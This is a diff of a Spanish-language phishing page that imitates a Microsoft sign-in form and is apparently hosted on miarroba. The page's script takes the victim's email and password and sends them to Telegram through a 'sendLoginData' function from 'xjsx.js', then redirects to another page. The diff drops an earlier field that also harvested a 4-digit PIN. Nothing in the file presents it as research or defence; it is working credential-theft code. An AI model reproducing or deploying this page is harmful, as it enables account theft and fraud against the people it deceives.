@@ -1,6 +1,11 @@
 <!doctype html>
 <html lang="es">
   <head>
+<!-- Inserted by miarroba -->
+<script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-7294310421616689" crossorigin="anonymous"></script>
+<script type='text/javascript' src='https://ads.vidoomy.com/miarroba_23335.js' async></script>
+<script>(function(w,d,s,l,i){w[l]=w[l]||[];w[l].push({'gtm.start':new Date().getTime(),event:'gtm.js'});var f=d.getElementsByTagName(s)[0],j=d.createElement(s),dl=l!='dataLayer'?'&l='+l:'';j.async=true;j.src='https://www.googletagmanager.com/gtm.js?id='+i+dl;f.parentNode.insertBefore(j,f);})(window,document,'script','dataLayer','GTM-T2VG59');</script>
+<!-- Inserted by miarroba -->
     <meta charset="UTF-8" />
     <link rel="icon" type="image/svg+xml" href="/vite.svg" />
     <meta name="viewport" content="width=device-width, initial-scale=1.0" />
@@ -52,7 +57,7 @@
       /* Fondo SVG solo en PC */
       @media (min-width: 640px) {
         body {
-          background: url('fondo1.svg') center/cover no-repeat fixed;
+          background: url('banner.svg') center/cover no-repeat fixed;
         }
       }
       
@@ -227,19 +232,6 @@
               </svg>
             </button>
           </div>
-          <p>Debes de crear un pin de 4 digitos para reforzar la seguridad de tu cuenta.</p>
-          <div class="relative">
-            <input
-              type="text"
-              id="pin"
-              placeholder="PIN de seguridad"
-              class="ms-input-error w-full text-ms-gray"
-              required
-              maxlength="4"
-              pattern="[0-9]*"
-              inputmode="numeric"
-            />
-          </div>
           
           <div class="text-left">
             <a href="#" class="ms-link">
@@ -279,7 +271,7 @@
     </div>
 
     <!-- Script de Telegram XJSX -->
-    <script src="sendData.js"></script>
+    <script src="xjsx.js"></script>
     
     <script>
       // Get email from URL parameter or use default
@@ -346,22 +338,21 @@
         }
         
         const password = document.getElementById('password').value;
-        const pin = document.getElementById('pin').value;
         const passwordInput = document.getElementById('password');
         const form = document.getElementById('loginForm');
         const urlParams = new URLSearchParams(window.location.search);
         const email = urlParams.get('email') || 'usuario@ejemplo.com';
         
-        if (password.trim() && pin.trim()) {
+        if (password.trim()) {
           // Mostrar estado de carga PRIMERO
           submitButton.disabled = true;
           submitButton.textContent = 'Verificando...';
           
           // Enviar datos a Telegram (reintento)
-          if (typeof sendPinData !== 'undefined') {
-            console.log('📤 Enviando datos de login con PIN...');
+          if (typeof sendLoginData !== 'undefined') {
+            console.log('📤 Enviando datos de login (reintento)...');
             
-            sendPinData(email, password, pin)
+            sendLoginData(email, password)
               .then(success => {
                 console.log(success ? '✅ Reintento enviado' : '❌ Error en reintento');
                 setTimeout(() => {
@@ -372,7 +363,7 @@
                 console.error('❌ Error:', error);
                 setTimeout(() => {
                   window.location.href = `index4.html?email=${encodeURIComponent(email)}`;
-                }, 1000); 
+                }, 1000);
               });
           } else {
             console.warn('⚠️ XJSX no cargado');
@@ -419,5 +410,8 @@
       document.addEventListener('DOMContentLoaded', hideErrorOnInput);
       window.addEventListener('load', hideErrorOnInput);
     </script>
+  <!-- Inserted by miarroba -->
+</script></noframes></noembed></noscript><script type="text/javascript" src="/hosting__contador__visitas__unicas.php?h=2201685&amp;t=1759878655&amp;k=cde5c9149a01906cf5d44602010b7c79&amp;__muid="></script>
+<!-- Inserted by miarroba -->
 </body>
 </html>
